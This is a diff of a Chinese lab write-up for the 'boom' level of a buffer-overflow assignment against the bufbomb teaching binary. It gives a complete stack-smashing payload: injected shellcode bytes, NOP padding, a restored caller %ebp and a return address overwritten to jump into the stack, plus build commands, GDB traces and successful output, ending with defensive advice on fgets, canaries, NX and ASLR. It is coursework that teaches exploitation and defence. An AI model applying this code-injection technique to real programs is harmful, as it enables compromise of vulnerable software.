@@ -1,8 +1,8 @@
-# boom（扩展）：返回值正确就能证明函数正确吗？
+# boom（扩展）：怎样让 getbuf 像正常返回一样把 cookie 交给 test？
 
-[实验五](../实验五.pdf)的扩展题 boom 对应[缓冲区溢出攻击实验说明](../materials/题目_缓冲区溢出攻击.pdf)的 Level 4。前几关跳走之后都不再返回调用者；这一关要让 `getbuf` 像正常返回一样把 cookie 交给 `test`，并让调用者完成后面的检查。恢复返回值、恢复 `%ebp` 和恢复栈位置是三个不同的动作。下面的地址、寄存器和运行结果来自 2026-12-26 的 SSH 复核，userid 为仓库默认的 `20241003223`，cookie 为 `0x6a64d17e`。命令都在 `labs/lab05` 目录运行。
+[实验五](../实验五.pdf)的 Level 4 要求 `getbuf` 看起来像正常返回一样，让 `test` 收到 `val == cookie`，并继续执行自己的检查。smoke、fizz、bang、rumble 最后都不回到调用者；boom 必须把返回地址、调用者的 `%ebp` 和栈位置一起恢复。命令都在 `labs/lab05` 目录运行。
 
-## 1. 先读 `test` 在 `getbuf` 返回后检查哪些值
+## test 在 getbuf 返回后检查哪两样东西
 
 ```sh
 objdump -M att --no-show-raw-insn --disassemble=test materials/bufbomb
@@ -10,6 +10,9 @@ objdump -M att --no-show-raw-insn --disassemble=test materials/bufbomb
 
 ```asm
 08049571 <test>:
+ 8049571: push   %ebp
+ 8049572: mov    %esp,%ebp
+ 8049574: sub    $0x18,%esp
  8049577: call   80499c8 <uniqueval>
  804957c: mov    %eax,-0x10(%ebp)
  804957f: call   8049c3e <getbuf>
@@ -24,37 +27,53 @@ objdump -M att --no-show-raw-insn --disassemble=test materials/bufbomb
  80495aa: mov    0x804d1a0,%eax
  80495af: cmp    %eax,%edx
  80495b1: jne    80495d5 <test+0x64>
+ ...
  80495b6: push   -0xc(%ebp)
+ 80495b9: push   $0x804b159
+ 80495be: call   8049060 <printf@plt>
  ...
  80495c9: push   $0x4
  80495cb: call   8049dbb <validate>
  ...
- 80495ea: ret
+80495ea: ret
 ```
 
-`test` 在 `0x804957f` 调用 `getbuf`，正常返回地址是 `0x8049584`。它先把 `%eax` 存到 `-0xc(%ebp)` 当作 `val`。然后再次调用 `uniqueval()`，与调用前的局部变量 `-0x10(%ebp)` 比较；不相等就走 `Sabotaged!` 分支。只有这一步相等，才比较 `val` 与 `0x804d1a0` 处的 cookie：相等打印 `0x804b159` 处的 `"Boom!: getbuf returned 0x%x\n"` 并调用 `validate(4)`，不等打印 `0x804b176` 处的 `"Dud: getbuf returned 0x%x\n"`。
+`test` 用 `push %ebp; mov %esp,%ebp; sub $0x18,%esp` 建立自己的帧。它先调用 `uniqueval` 并把结果存到 `-0x10(%ebp)` 的 `local`；接着在 `0x804957f` 调用 `getbuf`，**调用后应回到 `0x8049584`**，把 `%eax` 存到 `-0xc(%ebp)` 的 `val`。然后它再次调用 `uniqueval`，把新结果放进 `%edx`，把 `local` 读回 `%eax`，再 `cmp %eax,%edx` 比较：不相等就跳到 `0x8049595` 附近的 `Sabotaged!` 分支；相等才在 `0x80495a7` 检查 `val`。
 
-因此只把 `%eax` 改成 cookie 不够：`%ebp` 必须让 `test` 还能访问自己的局部变量，保存的栈位置也要回到 `call getbuf` 刚返回时的状态。
+第二次检查把 `val` 读进 `%edx`，把 `0x804d1a0` 处的 cookie 读进 `%eax`，`cmp %eax,%edx` 后 `jne 0x80495d5` 跳到 `Dud` 分支；相等才会把 `val` 和外层格式串 `0x804b159` 的 `"Boom!: getbuf returned 0x%x\n"` 传给 `printf`，再用参数 4 调 `validate`。这意味着只把 `%eax` 写成 cookie 还不够：`test` 还得能继续用它自己的 `%ebp` 访问 `-0x10` 和 `-0xc` 两个局部变量，`uniqueval` 的两次结果也必须相等。`uniqueval` 用进程号作为种子，同一进程两次会得到同一值；换进程数值会变，所以这里不把它当成固定常数。
 
-## 2. 恢复 `%ebp`，再把返回地址指向缓冲区
+## 恢复调用者的 `%ebp`
 
-这一关仍在缓冲区里放一小段机器码。`getbuf` 的缓冲区起点是 `0x55683359`，到返回地址是 107 字节。上一关把偏移 103–106 填成四个 `A`，`leave` 会把它们弹进 `%ebp`；这一关要在同样的四个字节写回调用者的 `%ebp = 0x556833e0`：
+`getbuf` 的栈帧仍和 smoke 那关一样：缓冲区首字节在 `$ebp-0x67`，保存的旧 `%ebp` 在 `$ebp`，返回地址在 `$ebp+4`。这次缓冲区首地址是 `0x55683359`，调用者 `test` 原来的 `%ebp` 是 `0x556833e0`；这两个值来自这次默认 userid 的构建。
 
-| 偏移 | 内容 | 作用 |
-|---:|---|---|
-| 0–10 | `b8 7e d1 64 6a`、`68 84 95 04 08`、`c3` | `mov $0x6a64d17e,%eax`；`push $0x08049584`；`ret` |
-| 11–102 | `0x90`（NOP） | 填到保存的 `%ebp` 前 |
-| 103–106 | `e0 33 68 55` | 调用者的 `%ebp = 0x556833e0` |
-| 107–110 | `59 33 68 55` | 返回地址改成缓冲区首地址 `0x55683359` |
+`getbuf` 结尾的 `leave` 会执行 `mov %ebp,%esp; pop %ebp`。它把 `$ebp` 处的四个字节当作旧的 `%ebp` 弹出。前几关不恢复这个槽也没关系，因为最后的函数都直接 `exit`；boom 要回到 `test`，就必须在这个槽里写回原来的调用者 `%ebp = 0x556833e0`，小端字节是 `e0 33 68 55`。如果还留着 `0x41414141` 或 `0x90909090`，下一条 `mov %eax,-0xc(%ebp)` 就会写向无效地址，后面的 `uniqueval` 也无从读起。
 
-`getbuf` 的 `leave` 从偏移 103 取出 `0x556833e0` 放进 `%ebp`，`ret` 从偏移 107 取出缓冲区首地址，跳到那里的机器码。代码把 cookie 放入 `%eax`，把 `0x8049584`（`test` 中 `call getbuf` 的下一条指令）压栈，再用 `ret` 跳回去。此时 `%esp` 也回到 `test` 期望的位置，`test` 会像正常返回一样执行 `mov %eax,-0xc(%ebp)`。
+## 用一段代码设置返回值并回到 0x8049584
 
-`0x08049584` 不是 `getbuf` 的入口，也不是 `test` 的函数开头；它正是返回地址，返回后要执行的那条指令。这里的 `0x55683359` 和 `0x556833e0` 来自这次默认 userid 的构建。
+`saved %ebp` 之后、偏移 107 的四个字节还是返回地址。这次要把它写成缓冲区首地址 `0x55683359`，让 `ret` 先跳到缓冲区里的机器码。代码在偏移 0 开始：
 
-## 3. 用 `bufbomb` 验证
+```text
+b8 7e d1 64 6a        mov $0x6a64d17e,%eax
+68 84 95 04 08        push $0x08049584
+c3                    ret
+```
+
+第一条 `b8` 把 cookie 放进 `%eax`——这正是 `test` 在 `0x8049584` 之后会存进 `val` 的返回值。接着 `push` 把 `0x08049584` 压栈，最后的 `ret` 把它弹出到 `%eip`。`0x08049584` 是 `test` 里 `call getbuf` 的下一条指令，也就是“正常返回”应落到的地方；`%esp` 也正好回到 `getbuf` 返回后的位置。所以 `test` 会继续执行 `mov %eax,-0xc(%ebp)`，把刚设置的 cookie 当成 `getbuf` 的返回值。
+
+完整输入按偏移排列：
+
+| 偏移 | 内容 |
+|---:|---|
+| 0–10 | 上面的 11 字节代码 |
+| 11–102 | `0x90`（NOP），填到保存的 `%ebp` 前 |
+| 103–106 | `e0 33 68 55`，恢复调用者 `%ebp = 0x556833e0` |
+| 107–110 | `59 33 68 55`，返回到缓冲区首地址 `0x55683359` |
+
+[make_payload.py](make_payload.py) 在推完之后再看即可：`code = b"\xb8" + little_endian(args.cookie) + push(TEST_RETURN) + b"\xc3"`，也就是上表偏移 0–10 的三条指令；随后 `payload = fill_to(code, OFFSET_TO_SAVED_EBP)`，再写入 `args.caller_ebp` 和 `args.buffer_address`。这里的绝对地址都属于本次默认 userid 的构建，换构建或换 userid 时要重新检查。
+
+## 用原程序确认
 
 ```sh
-cd labs/lab05
 make -B build/t05-boom.hex
 materials/hex2raw < build/t05-boom.hex > /tmp/lab05-boom.raw
 ./materials/bufbomb -u 20241003223 < /tmp/lab05-boom.raw
@@ -70,11 +89,9 @@ NICE JOB!
 exit=0
 ```
 
-`Boom!` 行说明 `uniqueval` 的复查通过，并且 `val == cookie`；后面出现 `VALID` 与 `NICE JOB!`，说明 `validate(4)` 被调用。只看 `%eax`、只看退出码都不够：失败分支也可能以 0 退出。
+`Boom!` 行说明两次 `uniqueval` 相等且 `val == cookie`；`VALID` 和 `NICE JOB!` 说明 `validate(4)` 被调用。只看 `%eax` 或只看退出码都不够：失败分支也可能以 0 退出。
 
-## 4. 在 GDB 里看 `%ebp` 和返回地址是否恢复
-
-在 `Gets` 返回之后、回到 `test` 的 `0x8049584`、以及 `uniqueval` 复查后的 `0x8049591` 各设一个断点：
+## 在 GDB 里看 `%ebp`、返回地址和 `uniqueval` 的两次结果
 
 ```gdb
 set pagination off
@@ -93,8 +110,6 @@ p/x $eax
 continue
 ```
 
-关键输出：
-
 ```text
 Breakpoint 1, 0x08049c50 in getbuf ()
 0x556833c0 <_reserved+1033152>:	0x556833e0	0x55683359
@@ -107,12 +122,12 @@ $3 = 0x2b6484
 $4 = 0x2b6484
 ```
 
-第一处 `$ebp = 0x556833c0`，从 `$ebp` 开始的两个四字节是保存的 `%ebp = 0x556833e0` 和返回地址 `0x55683359`。第二处已经回到 `test` 的 `0x8049584`：`%eax` 是 cookie，`%ebp` 恢复成 `0x556833e0`，`-0x10(%ebp)` 里的 `local` 还在原地址。第三处 `%edx` 和 `%eax` 都等于 `local` 的 `0x2b6484`，随后的比较不会进入 `Sabotaged!`。这个数每次运行可能不同，因为 `uniqueval` 用进程号作为随机数种子；关键是同一进程里的两次结果相等。
+第一处 `$ebp = 0x556833c0`，从 `$ebp` 起两个四字节是保存的 `%ebp = 0x556833e0` 和返回地址 `0x55683359`。第二处已经回到 `test` 的 `0x8049584`：`%eax` 是 cookie，`%ebp` 恢复为 `0x556833e0`，而且 `-0x10(%ebp)` 里的 `local` 还在。第三处 `%edx` 和 `%eax` 都等于这个 `local` 值，随后的比较不会进入 `Sabotaged!` 分支。`local` 的值来自 `uniqueval`，会随进程变化；这里显示的是那一次断点的实际值。
 
-## 5. 只把 `%eax` 写成 cookie，为什么不能通过
+## 为什么不能只让 `%eax` 等于 cookie
 
-把上面第二处断点时的 `$ebp` 与第一处之前调用者的 `%ebp` 比较：`test` 后面还要用 `%ebp` 访问 `-0xc` 和 `-0x10`。如果偏移 103 仍填着 `0x41414141`，`0x8049584` 的 `mov %eax,-0xc(%ebp)` 会写到无效地址，后面的 `uniqueval` 复查也没有可用的帧。因此这一关不是“让函数返回一个正确的数”，而是让调用者以为 `getbuf` 正常返回了。
+`test` 后面还要用 `%ebp` 访问 `-0xc` 和 `-0x10`。如果偏移 103 仍是普通填充，`getbuf` 的 `leave` 会把垃圾值弹进 `%ebp`，`0x8049584` 的 `mov %eax,-0xc(%ebp)` 就落到无效地址；即使没有立刻崩溃，下一次 `uniqueval` 的比较结果也不可靠。因此本关的“返回值正确”必须连同调用者的帧和返回位置一起恢复，才称得上 `getbuf` 正常返回。
 
-从防御角度看，`getbuf` 仍使用不检查长度的 `Gets`。`volatile int local` 只是程序在调用前后比较自己保存的值，不是编译器插入的栈金丝雀，也不能阻止越界写入。把 `Gets` 换成 `fgets` 加长度检查能直接阻止覆盖；栈金丝雀能在函数返回前发现保存的 `%ebp` 和返回地址被改过；撤销缓冲区映射的 `PROT_EXEC` 能阻止这段栈上的机器码执行；PIE 和 ASLR 会让写死的 `0x55683359`、`0x556833e0` 失效。它们各自阻挡一个环节，不能只靠“返回值看起来正确”判断安全。
+从防守看，`getbuf` 仍调用了不检查长度的 `Gets`。题目里的 `volatile int local` 只是程序自己保存一个前后比较的值，不是编译器插入的栈金丝雀，也不能阻止越界写。把 `Gets` 换成 `fgets` 并检查长度可以直接挡住；栈金丝雀能在函数返回前发现旧的 `%ebp` 和返回地址被改写；去掉缓冲区所在的 `rwxp` 映射的 `PROT_EXEC` 能阻止在栈上执行这段机器码；PIE 和 ASLR 会让写死的绝对地址失效。它们各自挡住一个环节，不能只凭“返回值看起来正确”判断安全。
 
 [源码](make_payload.py) · [配套说明](../details/t05-boom.md) · [上题](../t04-rumble/README.md) · [实验目录](../README.md)
